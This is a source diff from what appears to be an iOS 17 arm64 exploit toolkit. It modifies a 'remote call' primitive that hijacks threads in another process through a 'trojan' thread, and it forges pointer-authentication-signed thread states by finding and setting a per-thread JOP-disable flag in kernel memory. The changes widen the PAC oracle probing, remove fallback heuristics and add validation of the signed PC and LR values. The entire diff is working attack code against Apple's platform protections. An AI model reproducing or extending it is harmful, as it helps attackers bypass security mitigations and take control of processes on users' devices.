@@ -890,13 +890,12 @@ static bool rc_try_restore_cached_machine_flags(uint64_t selfThreadAddr, uint64_
     if (!rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2, off, mask)) {
         return false;
     }
-    off_thread_machine_flags = off;
-    g_RC_disableJopMask = mask;
-    g_RC_verifiedMachineFlagsOff = off;
-    g_RC_verifiedMachineFlagsMask = mask;
-    RC_BRIDGE_DIAG("ud=0x%x/%x", off_thread_machine_flags, g_RC_disableJopMask);
-    RC_DIAG("iOS17 arm64 machine_flags ud-cache off=0x%x bit=0x%x osv=%s",
-            off_thread_machine_flags, g_RC_disableJopMask, osv);
+    if (!pac_probe_ios17_slot_with_mask(off, mask)) {
+        return false;
+    }
+    RC_BRIDGE_DIAG("ud-oracle=0x%x/%x", off, mask);
+    RC_DIAG("iOS17 arm64 PAC oracle verified ud-cache off=0x%x bit=0x%x osv=%s",
+            off, mask, osv);
     return true;
 }
 
@@ -1166,7 +1165,7 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     char probeDiag[180];
     size_t pPos = 0;
     probeDiag[0] = '\0';
-    for (int i = 0; i < nCands && oracleTries < 10; i++) {
+    for (int i = 0; i < nCands && oracleTries < 24; i++) {
         const RcFlagsCand *c = &cands[i];
         oracleTries++;
         if (pac_probe_ios17_slot_with_mask(c->off, c->mask)) {
@@ -1184,9 +1183,9 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     }
 
     int pairTries = 0;
-    int pairBound = nCands < 6 ? nCands : 6;
-    for (int i = 0; i < pairBound && pairTries < 8; i++) {
-        for (int j = i + 1; j < pairBound && pairTries < 8; j++) {
+    int pairBound = nCands < 8 ? nCands : 8;
+    for (int i = 0; i < pairBound && pairTries < 12; i++) {
+        for (int j = i + 1; j < pairBound && pairTries < 12; j++) {
             if (cands[i].off == cands[j].off) continue;
             pairTries++;
             if (pac_probe_ios17_slot_pair(cands[i].off, cands[i].mask,
@@ -1207,65 +1206,12 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         }
     }
 
-    if (nBit0Cands >= 1) {
-        const RcFlagsCand *top = &bit0Cands[0];
-        int secondExact = (nBit0Cands > 1) ? bit0Cands[1].zeroExact : 0;
-        bool secondNearJop = (nBit0Cands > 1) ? bit0Cands[1].nearJop : false;
-        bool uniqueBit0 = (nBit0Cands == 1 && (top->zeroExact >= 2 || nSampled <= 2));
-        bool dominantMajority = (top->zeroExact >= 3 && top->zeroExact * 2 >= nSampled &&
-                                 (top->zeroExact > secondExact * 2 ||
-                                  (top->zeroExact > secondExact && top->nearJop && !secondNearJop)));
-        if (uniqueBit0 || dominantMajority) {
-            off_thread_machine_flags = top->off;
-            g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
-            RC_BRIDGE_DIAG("bit0=0x%x(sw=0x%x,ex=%d/%d,z=%d/%d%s)",
-                           off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
-                           top->zeroMask, nSampled, probeDiag);
-            RC_DIAG("iOS17 arm64 machine_flags bit0 off=0x%x sw=0x%x ex=%d/%d nxt=0x%x:%d%s [%s]",
-                    off_thread_machine_flags, top->sw1, top->zeroExact, nSampled,
-                    (nBit0Cands > 1) ? bit0Cands[1].off : 0U, secondExact, probeDiag, diagSummary);
-            return true;
-        }
-    }
-
-    if (nSingleCands >= 1) {
-        const RcFlagsCand *top = &singleCands[0];
-        int secondExact = (nSingleCands > 1) ? singleCands[1].zeroExact : 0;
-        bool secondNearJop = (nSingleCands > 1) ? singleCands[1].nearJop : false;
-        bool uniqueSingle = (nSingleCands == 1 && (top->zeroExact >= 2 || nSampled <= 2));
-        bool majoritySingle = (top->zeroExact >= 3 && top->zeroExact * 2 >= nSampled &&
-                               (top->zeroExact > secondExact * 2 ||
-                                (top->zeroExact > secondExact && top->nearJop && !secondNearJop)));
-        if (uniqueSingle || majoritySingle) {
-            off_thread_machine_flags = top->off;
-            g_RC_disableJopMask = top->mask;
-            RC_BRIDGE_DIAG("diff=0x%x/%x(sw=0x%x,ex=%d/%d,z=%d/%d%s)",
-                           off_thread_machine_flags, g_RC_disableJopMask, top->sw1,
-                           top->zeroExact, nSampled, top->zeroMask, nSampled, probeDiag);
-            RC_DIAG("iOS17 arm64 machine_flags diff off=0x%x mask=0x%x sw=0x%x ex=%d/%d%s [%s]",
-                    off_thread_machine_flags, g_RC_disableJopMask, top->sw1, top->zeroExact,
-                    nSampled, probeDiag, diagSummary);
-            return true;
-        }
-    }
-
     if (rc_try_restore_cached_machine_flags(selfThreadAddr, selfThreadAddr2, true)) {
         return true;
     }
 
-    for (int i = 0; i < nCands; i++) {
-        const RcFlagsCand *c = &cands[i];
-        if (c->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT && c->nearJop &&
-            c->zeroMask >= 3 && c->zeroMask * 2 >= nSampled) {
-            off_thread_machine_flags = c->off;
-            g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
-            RC_BRIDGE_DIAG("rawbit0=0x%x(sw=0x%x,z=%d/%d%s)",
-                           off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
-            RC_DIAG("iOS17 arm64 machine_flags nearJop-rawbit0 off=0x%x sw=0x%x z=%d/%d%s",
-                    off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
-            return true;
-        }
-    }
+    RC_FAIL_DIAG("iOS17 PAC oracle failed (c=%d s=%d b0=%d%s)",
+                 nCands, nSingleCands, nBit0Cands, probeDiag);
 
     for (int i = 0; i < nCands && i < 4 && dPos + 40 < sizeof(diagSummary); i++) {
         int m = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
@@ -1837,6 +1783,25 @@ void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
     }
 }
 
+static bool rc_signed_state_valid(uint64_t signerThread,
+                                  const arm_thread_state64_internal *st,
+                                  uint64_t rawPC,
+                                  uint64_t rawLR)
+{
+    if (!gIsPACSupported) return true;
+    if (!st || !st->__pc || st->__pc == (uint64_t)-1 ||
+        !st->__lr || st->__lr == (uint64_t)-1) {
+        return false;
+    }
+    if (!rc_thread_has_disabled_user_jop(signerThread)) {
+        if ((rawPC && st->__pc == native_strip(rawPC)) ||
+            (rawLR && st->__lr == native_strip(rawLR))) {
+            return false;
+        }
+    }
+    return true;
+}
+
 bool remote_call_current_success(void)
 {
     return g_RC_success;
@@ -2002,6 +1967,22 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
     exc.threadState.__x[6] = x6;
     exc.threadState.__x[7] = x7;
     sign_state(g_RC_trojanThreadAddr, &exc.threadState, pcAddr, FAKE_LR_TROJAN_CREATOR);
+    if (!rc_signed_state_valid(g_RC_trojanThreadAddr, &exc.threadState, pcAddr, FAKE_LR_TROJAN_CREATOR)) {
+        RC_FAIL_DIAG("temp/%s pac fail pc=0x%llx lr=0x%llx",
+                     name ?: "?",
+                     (unsigned long long)exc.threadState.__pc,
+                     (unsigned long long)exc.threadState.__lr);
+        RC_DIAG("temp/%s remote_pac failed (pc=0x%llx lr=0x%llx) — restoring unchanged",
+                name ?: "?",
+                (unsigned long long)exc.threadState.__pc,
+                (unsigned long long)exc.threadState.__lr);
+        rc_prepare_exception_reply(g_RC_trojanThreadAddr);
+        (void)reply_with_state_kr(&exc, &g_RC_originalState);
+        g_RC_creatorParkAbortedUnchanged = true;
+        g_RC_crossingPoisoned = true;
+        g_RC_success = false;
+        return 0;
+    }
     rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc, &exc.threadState);
 
@@ -3687,7 +3668,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     unsigned trappedMatches = 0;
     uint16_t opt0 = (g_RC_threadList.count > 0) ? thread_get_options(g_RC_threadList[0].unsignedLongLongValue) : 0;
     uint16_t opt1 = (g_RC_threadList.count > 1) ? thread_get_options(g_RC_threadList[1].unsignedLongLongValue) : 0;
-    if (terminus_is_active() && off_thread_options != 0) {
+    if (off_thread_options != 0) {
         uint64_t trappedAddr = 0;
         for (NSNumber *t in g_RC_threadList) {
             uint64_t addr = t.unsignedLongLongValue;
@@ -3760,6 +3741,18 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
 
     arm_thread_state64_internal newState = exc.threadState;
     sign_state(g_RC_trojanThreadAddr, &newState, FAKE_PC_TROJAN_CREATOR, FAKE_LR_TROJAN_CREATOR);
+    if (!rc_signed_state_valid(g_RC_trojanThreadAddr, &newState, FAKE_PC_TROJAN_CREATOR, FAKE_LR_TROJAN_CREATOR)) {
+        RC_FAIL_DIAG("creator-park pac fail pc=0x%llx lr=0x%llx",
+                     (unsigned long long)newState.__pc,
+                     (unsigned long long)newState.__lr);
+        RC_DIAG("creator-park remote_pac failed — restoring unchanged");
+        rc_prepare_exception_reply(g_RC_trojanThreadAddr);
+        (void)reply_with_state_kr(&exc, &exc.threadState);
+        g_RC_creatorParkAbortedUnchanged = true;
+        remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+        abandon_remote_call();
+        return -1;
+    }
     RC_DIAG("creator-park signer=0x%llx signedPC=0x%llx signedLR=0x%llx flags=0x%x",
             (unsigned long long)g_RC_trojanThreadAddr,
             (unsigned long long)newState.__pc,
